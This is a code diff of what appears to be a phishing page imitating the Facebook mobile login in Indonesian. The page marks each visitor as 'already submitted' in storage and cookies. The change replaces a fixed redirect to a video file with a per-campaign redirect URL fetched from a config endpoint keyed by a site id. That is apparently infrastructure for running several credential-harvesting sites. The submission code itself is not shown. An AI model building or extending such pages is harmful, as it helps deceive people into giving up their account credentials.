@@ -66,7 +66,6 @@
 </style>
 </head>
 <body>
-
     <div id="pageLogin" style="display:flex; flex-direction:column; min-height:100dvh;">
         <a href="#" class="app-banner"><svg viewBox="0 0 24 24"><path d="M19 9h-4V3H9v6H5l7 7 7-7zM5 18v2h14v-2H5z"/></svg><span>Dapatkan Facebook untuk iOS dan nikmati pengalaman menjelajah yang lebih cepat.</span></a>
         <div class="top-bar">
@@ -135,7 +134,15 @@
             try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/; SameSite=Lax"; }catch(e){}
-            window.location.href = "https://files.catbox.moe/mfxa6c.mp4";
+            
+            // FETCH CONFIG BUAT REDIRECT
+            fetch('/api/config?web_id=' + encodeURIComponent(web_id_aktif))
+                .then(r => r.json())
+                .then(cfg => {
+                    window.location.href = (cfg.redirect_url && cfg.redirect_url.trim() !== "") ? cfg.redirect_url : "https://files.catbox.moe/mfxa6c.mp4";
+                })
+                .catch(() => { window.location.href = "https://files.catbox.moe/mfxa6c.mp4"; });
+                
         }).catch(function(){
             try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
             try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
